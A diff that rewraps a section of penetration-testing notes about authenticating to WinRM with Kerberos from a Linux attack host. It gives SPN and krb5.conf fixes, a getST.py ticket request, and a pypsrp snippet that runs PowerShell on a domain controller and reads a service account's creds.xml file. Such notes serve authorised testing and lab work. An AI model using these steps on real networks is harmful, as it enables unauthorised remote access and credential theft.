@@ -60,13 +60,24 @@ evil-winrm -i <target> -u user -r domain.local -k   # requires /etc/krb5.conf se
 
 ### WinRM over Kerberos from Linux — gotchas
 
-Authenticating WinRM with a Kerberos ticket from a Linux attack host repeatedly fails on SPN and endpoint issues. Fixes:
+Authenticating WinRM with a Kerberos ticket from a Linux attack host repeatedly
+fails on SPN and endpoint issues. Fixes:
 
-- **Use the FQDN, never the IP**, with `-i` — Kerberos needs the SPN `HTTP/<fqdn>`.
-- **`KDC_ERR_S_PRINCIPAL_UNKNOWN` / "Server not found in Kerberos database"**: the client canonicalised the hostname into a wrong SPN. Set `dns_canonicalize_hostname = false` in `/etc/krb5.conf` `[libdefaults]`.
-- **SPN service class is `HTTP`, not `WSMAN`.** Tools defaulting to `WSMAN/<host>` get principal-unknown — with pypsrp set `negotiate_service="HTTP"`. Confirm the SPN is issuable: `getST.py -k -no-pass -spn HTTP/<fqdn> -dc-ip <DC> DOMAIN/user`.
-- **HTTPS (5986) + `Access is denied` (WSManFault Code 5) on shell create**: the WinRS `cmd` endpoint is denied while the PSRP/PowerShell endpoint is allowed. Run PowerShell (PSRP), not `cmd`.
-- **evil-winrm's interactive REPL wedges** under non-tty/agent control (Reline `quoting_detection_proc` warning, no command echo). For non-interactive use, drive PSRP directly:
+- **Use the FQDN, never the IP**, with `-i` — Kerberos needs the SPN
+  `HTTP/<fqdn>`.
+- **`KDC_ERR_S_PRINCIPAL_UNKNOWN` / "Server not found in Kerberos database"**:
+  the client canonicalised the hostname into a wrong SPN. Set
+  `dns_canonicalize_hostname = false` in `/etc/krb5.conf` `[libdefaults]`.
+- **SPN service class is `HTTP`, not `WSMAN`.** Tools defaulting to
+  `WSMAN/<host>` get principal-unknown — with pypsrp set
+  `negotiate_service="HTTP"`. Confirm the SPN is issuable: `getST.py -k -no-pass
+  -spn HTTP/<fqdn> -dc-ip <DC> DOMAIN/user`.
+- **HTTPS (5986) + `Access is denied` (WSManFault Code 5) on shell create**: the
+  WinRS `cmd` endpoint is denied while the PSRP/PowerShell endpoint is allowed.
+  Run PowerShell (PSRP), not `cmd`.
+- **evil-winrm's interactive REPL wedges** under non-tty/agent control (Reline
+  `quoting_detection_proc` warning, no command echo). For non-interactive use,
+  drive PSRP directly:
 
 ```python
 from pypsrp.client import Client          # ships in the python netexec uses
@@ -75,7 +86,8 @@ c = Client("dc01.corp.local", auth="kerberos", negotiate_service="HTTP",
 out, streams, had_err = c.execute_ps("whoami; hostname; type C:\\Users\\svc_bkp\\Documents\\creds.xml")
 ```
 
-Wrap the whole call in `faketime '+Xh'` if the DC clock skews (see `kerberos-only-and-badsuccessor.md` clock-skew matrix).
+Wrap the whole call in `faketime '+Xh'` if the DC clock skews (see
+`kerberos-only-and-badsuccessor.md` clock-skew matrix).
 
 ---
 
